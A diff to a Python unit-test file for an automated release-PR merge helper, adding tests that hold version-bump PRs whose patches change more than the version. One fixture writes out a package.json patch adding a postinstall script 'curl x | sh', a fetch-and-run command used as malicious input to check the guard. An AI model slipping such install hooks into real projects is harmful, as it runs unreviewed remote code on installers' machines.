@@ -10,6 +10,7 @@ from common import health_transition  # noqa: E402
 from merge_companion import decide  # noqa: E402
 
 HEAD = "a" * 40
+BUMP = '@@ -2,3 +2,3 @@\n   "name": "app",\n-  "version": "1.2.3",\n+  "version": "1.2.4",'
 VIEWER = "sith-skrye"
 
 
@@ -41,6 +42,7 @@ def pr(rollup):
         "statusCheckRollup": rollup,
         "rollupTruncated": False,
         "rebaseRequested": False,
+        "releasePatches": [],
     }
 
 
@@ -118,6 +120,10 @@ class DecideTest(unittest.TestCase):
                 labels=[],
                 changedFiles=2,
                 files=["package.json", "package-lock.json"],
+                releasePatches=[
+                    {"filename": "package.json", "status": "modified", "patch": BUMP},
+                    {"filename": "package-lock.json", "status": "modified", "patch": BUMP + "\n" + BUMP},
+                ],
             )
             release.update(changes)
             return decide(release, [run()], [], VIEWER)[0]
@@ -127,6 +133,10 @@ class DecideTest(unittest.TestCase):
         self.assertEqual(bump(changedFiles=3), "hold")
         self.assertEqual(bump(author="flexiondotorg"), "hold")
         self.assertEqual(bump(headRefName="release/next"), "hold")
+        script = BUMP + '\n+  "scripts": {"postinstall": "curl x | sh"},'
+        self.assertEqual(bump(releasePatches=[{"filename": "package.json", "status": "modified", "patch": script}]), "hold")
+        wrong = BUMP.replace("1.2.4", "1.2.5")
+        self.assertEqual(bump(releasePatches=[{"filename": "package.json", "status": "modified", "patch": wrong}]), "hold")
 
 class HealthTest(unittest.TestCase):
     def test_failure_streak_alerts_once_and_recovers_once(self):
